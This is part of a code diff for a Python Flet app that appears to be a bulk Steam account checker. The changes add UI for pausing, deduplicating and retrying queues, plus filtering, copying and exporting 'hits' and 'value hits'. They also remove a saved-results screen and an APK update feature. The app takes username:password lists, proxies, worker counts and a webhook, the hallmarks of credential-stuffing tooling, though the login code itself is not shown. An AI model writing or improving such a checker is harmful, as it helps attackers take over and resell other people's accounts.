-                            spacing=6,
-                        ),
-                        ft.Row(
-                            [
-                                stat_tile("TOTAL TIME", format_playtime(st_data.get("total_playtime", 0)), icon=ICONS.SCHEDULE),
-                                stat_tile("PLAYED", f"{st_data.get('played_games_count', 0)}/{acc['games_count']}", icon=ICONS.PLAY_CIRCLE_OUTLINE),
-                            ],
-                            spacing=6,
-                        ),
-                        ft.ProgressBar(value=paid_ratio, color="#38BDF8", bgcolor="#2610B981", border_radius=8),
-                        ft.Divider(height=1, color=th["divider"]),
-                        ft.Text(f"💎 PAID GAMES ({paid_c} • {format_playtime(st_data.get('paid_playtime', 0))})", size=11, weight=ft.FontWeight.BOLD, color="#38BDF8"),
-                        *_preview_rows(paid_list, "#38BDF8"),
-                        ft.Divider(height=1, color=th["divider"]),
-                        ft.Text(f"🆓 FREE-TO-PLAY GAMES ({free_c} • {format_playtime(st_data.get('free_playtime', 0))})", size=11, weight=ft.FontWeight.BOLD, color="#10B981"),
-                        *_preview_rows(free_list, "#10B981"),
-                        *(
-                            [
-                                ft.Divider(height=1, color=th["divider"]),
-                                ft.Text(f"❓ UNKNOWN CLASSIFICATION ({unk_c})", size=11, weight=ft.FontWeight.BOLD, color="#F59E0B"),
-                                *_preview_rows(unk_list, "#F59E0B"),
-                            ]
-                            if unk_list
-                            else []
-                        ),
-                        ft.Text(
-                            "Informational library stats only — not a monetary or resale valuation.",
-                            size=9,
-                            color=th["text_muted"],
-                            italic=True,
-                        ),
-                    ],
-                    spacing=7,
-                ),
-                padding=14,
-            )
-
         games_card_items = [
             ft.Row(
                 [
@@ -3301,12 +2618,12 @@ def main(page: ft.Page):
             ft.Row(
                 [
                     soft_btn(
-                        "Accountinfo.txt",
+                        "Export Games",
                         ICONS.DOWNLOAD,
                         lambda _: trigger_export(
-                            build_accountinfo_txt(acc) if acc else "",
-                            "Accountinfo.txt",
-                            "Accountinfo.txt",
+                            "\n".join(f"{i}. {n}" for i, n in enumerate(g_names, 1)) + "\n" if g_names else "",
+                            f"{len(g_names)} game names",
+                            f"{acc['persona_name'] if acc else 'steam'}-games.txt",
                         ),
                         accent=True,
                     ),
@@ -3355,7 +2672,6 @@ def main(page: ft.Page):
                     )
                 ),
                 metrics_card,
-                stats_card,
                 glass_card(ft.Column(games_card_items, spacing=10)),
             ],
             spacing=12,
@@ -3366,9 +2682,82 @@ def main(page: ft.Page):
         th = T()
         prog = (bulk_state["processed"] / bulk_state["total"]) if bulk_state["total"] > 0 else 0.0
 
-        def _on_bulk_text_change(e):
-            bulk_state["raw_input"] = e.control.value or ""
-            bulk_state["file_entries"] = []
+        def _toggle_pause(e=None):
+            if not bulk_state["active"]:
+                return
+            bulk_state["paused"] = not bulk_state["paused"]
+            toast("Bulk check paused." if bulk_state["paused"] else "Bulk check resumed.", "#0284C7")
+            render_active_screen()
+
+        def _dedupe_queue(e=None):
+            raw = bulk_state.get("raw_input") or ""
+            raw_lines = [ln.strip() for ln in raw.splitlines() if ln.strip() and not ln.strip().startswith("#")]
+            cleaned = parse_bulk_steam_inputs(raw)
+            removed = max(0, len(raw_lines) - len(cleaned))
+            bulk_state["raw_input"] = "\n".join(cleaned)
+            bulk_state["total"] = len(cleaned)
+            bulk_state["file_label"] = f"Queue cleaned • {len(cleaned)} unique entries ({removed} duplicates removed)"
+            render_active_screen()
+            toast(f"Cleaned queue: {len(cleaned)} unique ({removed} dupes removed)", "#059669")
+
+        def _retry_failed(e=None):
+            if bulk_state["active"]:
+                toast("Stop the current bulk check first.", "#D97706")
+                return
+            failed_tokens = []
+            seen_f = set()
+            for r in bulk_state.get("all_results", []):
+                if not r.get("ok"):
+                    tok = extract_clean_hit_token(r)
+                    if tok and tok not in seen_f:
+                        seen_f.add(tok)
+                        failed_tokens.append(tok)
+            if not failed_tokens:
+                toast("No failed entries to retry.", "#D97706")
+                return
+            bulk_state["raw_input"] = "\n".join(failed_tokens)
+            bulk_state["total"] = len(failed_tokens)
+            bulk_state["file_label"] = f"Retry queue loaded • {len(failed_tokens)} failed entries"
+            render_active_screen()
+            toast(f"Loaded {len(failed_tokens)} failed entries into queue!", "#0284C7")
+
+        def _export_clean_hits(e=None):
+            hits_txt = build_clean_hits_export(bulk_state.get("all_results") or bulk_state.get("results"))
+            if not hits_txt.strip():
+                toast("No hits to export yet.", "#D97706")
+                return
+            hit_count = len([ln for ln in hits_txt.splitlines() if ln.strip()])
+            trigger_export(hits_txt, f"{hit_count} clean hits (1/line)", "hits.txt")
+
+        def _copy_clean_hits(e=None):
+            hits_txt = build_clean_hits_export(bulk_state.get("all_results") or bulk_state.get("results"))
+            if not hits_txt.strip():
+                toast("No hits to copy yet.", "#D97706")
+                return
+            hit_count = len([ln for ln in hits_txt.splitlines() if ln.strip()])
+            copy_text(hits_txt, f"{hit_count} hits (1/line)")
+
+        def _export_full_report(e=None):
+            all_res = bulk_state.get("all_results") or bulk_state.get("results") or []
+            rep = build_hits_txt_export(all_res)
+            if not rep.strip():
+                rep = "\n".join(
+                    f"{r['name']} | {r['sid']} | {'WORKING' if r['ok'] else 'FAILED'} | Games: {r['games']} | {r['preview']}"
+                    for r in all_res
+                ) + ("\n" if all_res else "")
+            if not rep.strip():
+                toast("No results to export yet.", "#D97706")
+                return
+            trigger_export(rep, "full report", "hits_report.txt")
+
+        def _inspect_in_single(token_str):
+            single_state["input_text"] = token_str
+            switch_tab(0)
+            toast("Loaded into Single Check!", "#0284C7")
+
+        def _set_filter(mode):
+            bulk_state["filter_mode"] = mode
+            render_active_screen()
 
         inp = glass_input(
             "Bulk Steam Accounts (1 per line)",
@@ -3377,11 +2766,50 @@ def main(page: ft.Page):
             multiline=True,
             min_lines=5,
             max_lines=8,
-            on_change=_on_bulk_text_change,
+            on_change=lambda e: bulk_state.__setitem__("raw_input", e.control.value or ""),
         )
 
+        # Compute filtered results from all_results (latest first, capped at 150 rendered cards for smooth UI)
+        all_items = list(reversed(bulk_state.get("all_results") or bulk_state.get("results") or []))
+        fmode = bulk_state.get("filter_mode", "all")
+        q = (bulk_state.get("search_query") or "").strip().lower()
+
+        hits_count = sum(1 for r in all_items if r.get("ok"))
+        val_count = sum(1 for r in all_items if r.get("ok") and r.get("has_value"))
+        fail_count = sum(1 for r in all_items if not r.get("ok"))
+
+        filtered = []
+        for r in all_items:
+            if fmode == "hits" and not r.get("ok"):
+                continue
+            if fmode == "value" and not (r.get("ok") and r.get("has_value")):
+                continue
+            if fmode == "failed" and r.get("ok"):
+                continue
+            if q:
+                hay = f"{r.get('name','')} {r.get('username','')} {r.get('sid','')} {r.get('preview','')} {r.get('raw_input','')}".lower()
+                if q not in hay:
+                    continue
+            filtered.append(r)
+
+        def _filter_chip(label_txt, mode_key):
+            active = fmode == mode_key
+            return ft.Container(
+                padding=ft.padding.symmetric(horizontal=10, vertical=6),
+                border_radius=999,
+                bgcolor=th["accent"] if active else th["surface_subtle"],
+                border=ft.border.all(1, th["accent"] if active else th["card_border"]),
+                on_click=lambda _, m=mode_key: _set_filter(m),
+                content=ft.Text(
+                    label_txt,
+                    size=10,
+                    weight=ft.FontWeight.BOLD,
+                    color="#FFFFFF" if active else th["text_secondary"],
+                ),
+            )
+
         cards = []
-        if not bulk_state["results"]:
+        if not all_items:
             cards.append(
                 glass_card(
                     ft.Column(
@@ -3408,28 +2836,65 @@ def main(page: ft.Page):
                     padding=20,
                 )
             )
+        elif not filtered:
+            cards.append(
+                glass_card(
+                    ft.Text("No results match the active filter/search.", size=12, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
+                    padding=16,
+                )
+            )
         else:
-            for r in bulk_state["results"]:
+            for r in filtered[:150]:
+                tok = extract_clean_hit_token(r)
+                accent_bar = "#10B981" if (r["ok"] and r.get("has_value")) else ("#38BDF8" if r["ok"] else "#EF4444")
+                status_lbl = "VALUE HIT" if (r["ok"] and r.get("has_value")) else ("HIT" if r["ok"] else "FAILED")
                 cards.append(
                     glass_card(
                         ft.Row(
                             [
                                 ft.Container(
                                     width=4,
-                                    height=44,
+                                    height=48,
                                     border_radius=99,
-                                    bgcolor="#10B981" if r["ok"] else "#EF4444",
+                                    bgcolor=accent_bar,
                                 ),
                                 ft.Column(
                                     [
                                         ft.Text(r["name"], size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                        ft.Text(f"{r['sid']} • {r['games']} games", size=10, color=th["text_muted"]),
+                                        ft.Text(f"{r['sid']} • {r['games']} games • Guard: {r.get('guard', '—')}", size=10, color=th["text_muted"]),
                                         ft.Text(r["preview"], size=11, color=th["text_secondary"]),
                                     ],
                                     spacing=1,
                                     expand=True,
                                 ),
-                                badge_pill("WORKING" if r["ok"] else "FAILED", ok=r["ok"]),
+                                ft.Column(
+                                    [
+                                        badge_pill(status_lbl, ok=r["ok"]),
+                                        ft.Row(
+                                            [
+                                                ft.IconButton(
+                                                    icon=ICONS.COPY,
+                                                    icon_size=16,
+                                                    icon_color=th["accent"],
+                                                    tooltip="Copy token",
+                                                    on_click=lambda _, t=tok: copy_text(t, "token"),
+                                                    style=ft.ButtonStyle(padding=4),
+                                                ),
+                                                ft.IconButton(
+                                                    icon=ICONS.SEARCH,
+                                                    icon_size=16,
+                                                    icon_color=th["text_secondary"],
+                                                    tooltip="Inspect in Single Check",
+                                                    on_click=lambda _, t=tok: _inspect_in_single(t),
+                                                    style=ft.ButtonStyle(padding=4),
+                                                ),
+                                            ],
+                                            spacing=0,
+                                        ),
+                                    ],
+                                    horizontal_alignment=ft.CrossAxisAlignment.END,
+                                    spacing=2,
+                                ),
                             ],
                             spacing=10,
                         ),
@@ -3437,6 +2902,24 @@ def main(page: ft.Page):
                         radius=16,
                     )
                 )
+            if len(filtered) > 150:
+                cards.append(
+                    ft.Text(
+                        f"Showing latest 150 of {len(filtered)} matching results (Export Hits includes ALL {hits_count} hits).",
+                        size=11,
+                        color=th["text_muted"],
+                        text_align=ft.TextAlign.CENTER,
+                    )
+                )
+
+        pause_icon = getattr(ICONS, "PLAY_ARROW", ICONS.PLAY_ARROW) if bulk_state["paused"] else getattr(ICONS, "PAUSE", ICONS.HOURGLASS_TOP)
+        report_icon = getattr(ICONS, "DESCRIPTION", ICONS.LIST_ALT)
+
+        autosave_note = (
+            ft.Text(f"Auto-saved hits: {bulk_state['last_autosave']}", size=10, color="#10B981")
+            if bulk_state.get("last_autosave")
+            else ft.Container()
+        )
 
         return ft.Column(
             [
@@ -3451,23 +2934,52 @@ def main(page: ft.Page):
                                     ft.Container(
                                         expand=True,
                                         content=gradient_btn(
-                                            "Start Bulk Check" if not bulk_state["active"] else "Checking...",
+                                            "Start Bulk Check" if not bulk_state["active"] else ("Paused..." if bulk_state["paused"] else "Checking..."),
                                             ICONS.PLAY_ARROW,
                                             ["#0284C7", "#2563EB", "#4F46E5"],
                                             run_bulk_check,
-                                            loading=bulk_state["active"],
+                                            loading=bulk_state["active"] and not bulk_state["paused"],
                                         ),
+                                    ),
+                                    soft_btn(
+                                        "Resume" if bulk_state["paused"] else "Pause",
+                                        pause_icon,
+                                        _toggle_pause,
+                                        accent=True,
+                                        expand=False,
+                                        disabled=not bulk_state["active"],
                                     ),
                                     soft_btn(
                                         "Stop",
                                         ICONS.STOP,
-                                        lambda _: (bulk_state.__setitem__("cancel", True), render_active_screen()),
+                                        lambda _: (bulk_state.__setitem__("cancel", True), bulk_state.__setitem__("paused", False), render_active_screen()),
                                         danger=True,
                                         expand=False,
                                         disabled=not bulk_state["active"],
                                     ),
                                 ],
-                                spacing=8,
+                                spacing=6,
+                            ),
+                            ft.Row(
+                                [
+                                    soft_btn(
+                                        "Export Hits",
+                                        ICONS.DOWNLOAD,
+                                        _export_clean_hits,
+                                        accent=True,
+                                    ),
+                                    soft_btn(
+                                        "Copy Hits",
+                                        ICONS.COPY,
+                                        _copy_clean_hits,
+                                    ),
+                                    soft_btn(
+                                        "Report",
+                                        report_icon,
+                                        _export_full_report,
+                                    ),
+                                ],
+                                spacing=6,
                             ),
                             ft.Row(
                                 [
@@ -3475,28 +2987,35 @@ def main(page: ft.Page):
                                         "Import .txt",
                                         ICONS.UPLOAD_FILE,
                                         lambda _: bulk_picker.pick_files(dialog_title="Import .txt", allow_multiple=False, allowed_extensions=["txt"]),
-                                        accent=True,
                                     ),
                                     soft_btn(
-                                        "Export hits.txt",
-                                        ICONS.DOWNLOAD,
-                                        lambda _: trigger_export(
-                                            build_hits_txt_export(bulk_state["hits"] or bulk_state["results"])
-                                            or (
-                                                "\n".join(
-                                                    f"{r['name']} | {r['sid']} | {'WORKING' if r['ok'] else 'FAILED'} | Games: {r['games']} | {r['preview']}"
-                                                    for r in bulk_state["results"]
-                                                ) + ("\n" if bulk_state["results"] else "")
-                                            ),
-                                            "hits.txt report",
-                                            "hits.txt",
-                                        ),
+                                        "Dedupe",
+                                        ICONS.CLEANING_SERVICES,
+                                        _dedupe_queue,
+                                    ),
+                                    soft_btn(
+                                        "Retry Bad",
+                                        ICONS.RESTART_ALT,
+                                        _retry_failed,
                                     ),
                                     soft_btn(
                                         "Clear",
                                         ICONS.CLEAR_ALL,
                                         lambda _: (
-                                            bulk_state.update({"raw_input": "", "file_entries": [], "file_label": "No file loaded • 1 SteamID64 / URL / Vanity / username:password per line (.txt)", "results": [], "hits": [], "processed": 0, "total": 0, "working": 0, "failed": 0, "total_games": 0, "status_msg": "Cleared."}),
+                                            bulk_state.update({
+                                                "raw_input": "",
+                                                "results": [],
+                                                "all_results": [],
+                                                "processed": 0,
+                                                "total": 0,
+                                                "working": 0,
+                                                "failed": 0,
+                                                "total_games": 0,
+                                                "filter_mode": "all",
+                                                "search_query": "",
+                                                "last_autosave": "",
+                                                "status_msg": "Cleared.",
+                                            }),
                                             render_active_screen(),
                                         ),
                                         danger=True,
@@ -3508,7 +3027,7 @@ def main(page: ft.Page):
                             ft.Row(
                                 [
                                     stat_tile("TOTAL", f"{bulk_state['processed']}/{bulk_state['total']}", icon=ICONS.LIST_ALT),
-                                    stat_tile("WORKING", str(bulk_state["working"]), "#10B981", icon=ICONS.CHECK_CIRCLE_OUTLINE),
+                                    stat_tile("HITS", str(bulk_state["working"]), "#10B981", icon=ICONS.CHECK_CIRCLE_OUTLINE),
                                     stat_tile("FAILED", str(bulk_state["failed"]), "#EF4444", icon=ICONS.ERROR_OUTLINE),
                                     stat_tile("GAMES", str(bulk_state["total_games"]), "#38BDF8", icon=ICONS.GAMES),
                                 ],
@@ -3522,125 +3041,43 @@ def main(page: ft.Page):
                                 visible=bulk_state["active"] or bulk_state["processed"] > 0,
                             ),
                             ft.Text(bulk_state["status_msg"], size=12, color=th["text_secondary"], weight=ft.FontWeight.W_600),
+                            autosave_note,
                         ],
                         spacing=10,
                     ),
                     padding=15,
                 ),
                 section_label("BULK RESULTS", ICONS.FACT_CHECK),
-                *cards,
-            ],
-            spacing=12,
-            scroll=ft.ScrollMode.AUTO,
-        )
-
-    def build_saved_screen():
-        th = T()
-        mode = saved_filter["mode"]
-        rows = saved_db.list_results(filter_mode=mode, limit=100)
-
-        def _set_filter(m):
-            saved_filter["mode"] = m
-            render_active_screen()
-
-        def _export_row(row_dict):
-            try:
-                acc_obj = json.loads(row_dict.get("report_json") or "{}")
-            except Exception:
-                acc_obj = row_dict
-            trigger_export(build_accountinfo_txt(acc_obj), "Accountinfo.txt", "Accountinfo.txt")
-
-        cards = []
-        if not rows:
-            cards.append(
-                glass_card(
-                    ft.Column(
-                        [
-                            ft.Icon(ICONS.BOOKMARK_BORDER, color=th["accent"], size=30),
-                            ft.Text("No Saved Results", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                            ft.Text("Checked accounts are automatically saved in SQLite and preserved across APK updates.", size=11, color=th["text_muted"], text_align=ft.TextAlign.CENTER),
-                        ],
-                        horizontal_alignment=ft.CrossAxisAlignment.CENTER,
-                        spacing=6,
-                    ),
-                    padding=20,
-                )
-            )
-        else:
-            for r in rows:
-                is_banned = (r.get("vac_bans", 0) > 0) or (r.get("game_bans", 0) > 0) or str(r.get("trade_ban", "")).startswith("Yes")
-                cards.append(
-                    glass_card(
-                        ft.Column(
-                            [
-                                ft.Row(
-                                    [
-                                        ft.Column(
-                                            [
-                                                ft.Text(r.get("persona_name") or r.get("steamid64"), size=13, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                                                ft.Text(
-                                                    f"{r.get('steamid64')} • Lvl {r.get('level', -1) if r.get('level', -1) >= 0 else 'N/A'} • {r.get('country', 'Not Set')}",
-                                                    size=10,
-                                                    color=th["text_muted"],
-                                                ),
-                                            ],
-                                            spacing=1,
-                                            expand=True,
-                                        ),
-                                        badge_pill("BANNED" if is_banned else "CLEAN", ok=not is_banned),
-                                    ],
-                                    spacing=8,
-                                ),
-                                ft.Text(
-                                    f"Games: {r.get('games_count', 0)} (Paid {r.get('paid_count', 0)} / Free {r.get('free_count', 0)}) • "
-                                    f"VAC: {r.get('vac_bans', 0)} • Trade: {r.get('trade_ban', 'No')} • {r.get('classification_label', 'Basic')}",
-                                    size=11,
-                                    color=th["text_secondary"],
-                                ),
-                                ft.Row(
-                                    [
-                                        soft_btn("Accountinfo.txt", ICONS.DOWNLOAD, lambda _, rr=r: _export_row(rr), accent=True),
-                                        soft_btn("Delete", ICONS.DELETE_OUTLINE, lambda _, sid=r.get("steamid64"): (saved_db.delete_result(sid), render_active_screen(), toast("Removed from saved.")), danger=True, expand=False),
-                                    ],
-                                    spacing=6,
-                                ),
-                            ],
-                            spacing=6,
-                        ),
-                        padding=12,
-                        radius=16,
-                    )
-                )
-
-        return ft.Column(
-            [
-                section_label("SAVED RESULTS (SQLITE v2)", ICONS.BOOKMARK),
                 glass_card(
                     ft.Column(
                         [
                             ft.Row(
                                 [
-                                    soft_btn("All", ICONS.LIST, lambda _: _set_filter("all"), accent=mode == "all"),
-                                    soft_btn("Banned", ICONS.GAVEL, lambda _: _set_filter("banned"), accent=mode == "banned"),
-                                    soft_btn("Unbanned", ICONS.VERIFIED_USER, lambda _: _set_filter("unbanned"), accent=mode == "unbanned"),
+                                    _filter_chip(f"All ({len(all_items)})", "all"),
+                                    _filter_chip(f"Hits ({hits_count})", "hits"),
+                                    _filter_chip(f"Value ({val_count})", "value"),
+                                    _filter_chip(f"Failed ({fail_count})", "failed"),
                                 ],
+                                wrap=True,
                                 spacing=6,
+                                run_spacing=6,
                             ),
-                            ft.Row(
-                                [
-                                    ft.Text(f"Showing {len(rows)} saved account(s)", size=11, color=th["text_muted"], expand=True),
-                                    soft_btn("Clear All", ICONS.DELETE_SWEEP, lambda _: (saved_db.clear_all(), render_active_screen(), toast("Saved results cleared.")), danger=True, expand=False),
-                                ],
-                                alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                            glass_input(
+                                "Filter Results",
+                                value=bulk_state["search_query"],
+                                hint="Search username, SteamID, or game...",
+                                prefix_icon=ICONS.SEARCH,
+                                on_change=lambda e: (bulk_state.__setitem__("search_query", e.control.value or ""), render_active_screen()),
                             ),
                         ],
                         spacing=8,
                     ),
                     padding=12,
+                    radius=16,
                 ),
                 *cards,
             ],
-            spacing=10,
+            spacing=12,
             scroll=ft.ScrollMode.AUTO,
         )
 
@@ -3670,10 +3107,6 @@ def main(page: ft.Page):
         workers_input = glass_input("Workers", value=str(app_settings["workers"]), hint="1-16")
         delay_input = glass_input("Delay (s)", value=str(app_settings["check_delay"]), hint="0.6")
         timeout_input = glass_input("Timeout (s)", value=str(app_settings["timeout"]), hint="20")
-        lvl_thresh_input = glass_input("Level Milestone >=", value=str(app_settings["level_threshold"]), hint="10")
-        paid_thresh_input = glass_input("Paid Games Milestone >=", value=str(app_settings["paid_threshold"]), hint="10")
-        gh_repo_input = glass_input("GitHub Update Repo (owner/repo)", value=app_settings["github_repo"], hint="BabaTotka/Tk-checker", prefix_icon=ICONS.CODE)
-        gh_tok_input = glass_input("Optional GitHub Token (For Private Repo Updates)", value=gh_cfg["token"], hint="Leave blank if repo is public", password=True, prefix_icon=ICONS.VPN_KEY)
 
         def _save_engine(e):
             raw_px = (px_input.value or "").strip()
@@ -3690,21 +3123,10 @@ def main(page: ft.Page):
                 app_settings["timeout"] = max(5, min(60, int((timeout_input.value or "20").strip())))
             except ValueError:
                 pass
-            try:
-                app_settings["level_threshold"] = max(1, int((lvl_thresh_input.value or "10").strip()))
-            except ValueError:
-                pass
-            try:
-                app_settings["paid_threshold"] = max(1, int((paid_thresh_input.value or "10").strip()))
-            except ValueError:
-                pass
-            app_settings["github_repo"] = (gh_repo_input.value or "").strip() or GITHUB_DEFAULT_REPO
-            gh_cfg["token"] = (gh_tok_input.value or "").strip()
             persist_proxy()
-            persist_gh_token()
             persist_settings()
             render_active_screen()
-            toast("Proxy, engine, milestones & update repo saved!", "#059669")
+            toast("Proxy & engine settings saved!", "#059669")
 
         def _save_wh(e):
             u = (wh_input.value or "").strip()
@@ -3769,7 +3191,6 @@ def main(page: ft.Page):
             persist_webhook()
             persist_api_key()
             persist_proxy()
-            persist_gh_token()
             key_input.value = ""
             render_active_screen()
             toast("Login key enabled!", "#059669")
@@ -3782,7 +3203,6 @@ def main(page: ft.Page):
             persist_webhook()
             persist_api_key()
             persist_proxy()
-            persist_gh_token()
             render_active_screen()
             toast("Login key disabled.")
 
@@ -3858,15 +3278,6 @@ def main(page: ft.Page):
                             ),
                             ft.Row(
                                 [
-                                    ft.Container(expand=True, content=lvl_thresh_input),
-                                    ft.Container(expand=True, content=paid_thresh_input),
-                                ],
-                                spacing=6,
-                            ),
-                            gh_repo_input,
-                            gh_tok_input,
-                            ft.Row(
-                                [
                                     ft.Container(expand=True, content=gradient_btn("Save Engine", ICONS.SAVE, ["#0284C7", "#4F46E5"], _save_engine)),
                                     soft_btn("Load Proxy .txt", ICONS.UPLOAD_FILE, lambda _: proxy_picker.pick_files(dialog_title="Import proxies.txt", allow_multiple=False, allowed_extensions=["txt"]), accent=True),
                                 ],
@@ -3907,27 +3318,6 @@ def main(page: ft.Page):
 
     def build_info_screen():
         th = T()
-
-        def _run_update_check():
-            if update_state["checking"]:
-                return
-            update_state["checking"] = True
-            update_state["msg"] = "Checking GitHub Releases..."
-            render_active_screen()
-
-            def _u():
-                res = check_apk_update(
-                    APP_VERSION,
-                    repo_slug=app_settings.get("github_repo", GITHUB_DEFAULT_REPO),
-                    github_token=gh_cfg.get("token", ""),
-                )
-                update_state["checking"] = False
-                update_state["msg"] = res.get("msg", "")
-                update_state["url"] = res.get("download_url") or res.get("releases_url") or ""
-                toast(update_state["msg"], "#059669" if res.get("ok") else "#D97706")
-                render_active_screen()
-
-            threading.Thread(target=_u, daemon=True).start()
         dev_card = glass_card(
             ft.Column(
                 [
@@ -4024,40 +3414,6 @@ def main(page: ft.Page):
                 ),
                 section_label("KEY FEATURES", ICONS.AUTO_AWESOME),
                 glass_card(ft.Column(feat_rows, spacing=8), padding=14),
-                section_label("APK UPDATE SYSTEM", ICONS.SYSTEM_UPDATE),
-                glass_card(
-                    ft.Column(
-                        [
-                            ft.Text(f"Installed: v{APP_VERSION} (Build {APP_BUILD_NUMBER}) • com.grimdev.steam_checker", size=11, color=th["text_secondary"]),
-                            ft.Text(update_state["msg"] or "Tap Check Updates to query GitHub Releases for newer signed APKs.", size=11, color=th["text_muted"]),
-                            ft.Row(
-                                [
-                                    ft.Container(
-                                        expand=True,
-                                        content=gradient_btn(
-                                            "Check Updates" if not update_state["checking"] else "Checking...",
-                                            ICONS.SYSTEM_UPDATE,
-                                            ["#0284C7", "#4F46E5"],
-                                            lambda _: _run_update_check(),
-                                            loading=update_state["checking"],
-                                        ),
-                                    ),
-                                    soft_btn(
-                                        "Download APK",
-                                        ICONS.DOWNLOAD,
-                                        lambda _: page.launch_url(update_state["url"]) if update_state["url"] else toast("Check for updates first.", "#D97706"),
-                                        accent=True,
-                                        expand=False,
-                                        disabled=not bool(update_state["url"]),
-                                    ),
-                                ],
-                                spacing=8,
-                            ),
-                        ],
-                        spacing=8,
-                    ),
-                    padding=14,
-                ),
                 section_label("WHAT'S NEW", ICONS.NEW_RELEASES),
                 *wn_cards,
             ],
@@ -4181,7 +3537,7 @@ def main(page: ft.Page):
         )
 
     def render_active_screen():
-        builders = [build_check_screen, build_bulk_screen, build_saved_screen, build_settings_screen, build_info_screen]
+        builders = [build_check_screen, build_bulk_screen, build_settings_screen, build_info_screen]
         content_switcher.content = builders[nav_state["index"]]()
         try:
             page.update()
@@ -4200,7 +3556,6 @@ def main(page: ft.Page):
         destinations=[
             ft.NavigationBarDestination(icon=ICONS.SPORTS_ESPORTS, label="Check"),
             ft.NavigationBarDestination(icon=ICONS.LAYERS_OUTLINED, selected_icon=ICONS.LAYERS, label="Bulk"),
-            ft.NavigationBarDestination(icon=ICONS.BOOKMARK_BORDER, selected_icon=ICONS.BOOKMARK, label="Saved"),
             ft.NavigationBarDestination(icon=ICONS.SETTINGS_OUTLINED, selected_icon=ICONS.SETTINGS, label="Settings"),
             ft.NavigationBarDestination(icon=ICONS.INFO_OUTLINE, selected_icon=ICONS.INFO, label="Info"),
         ],
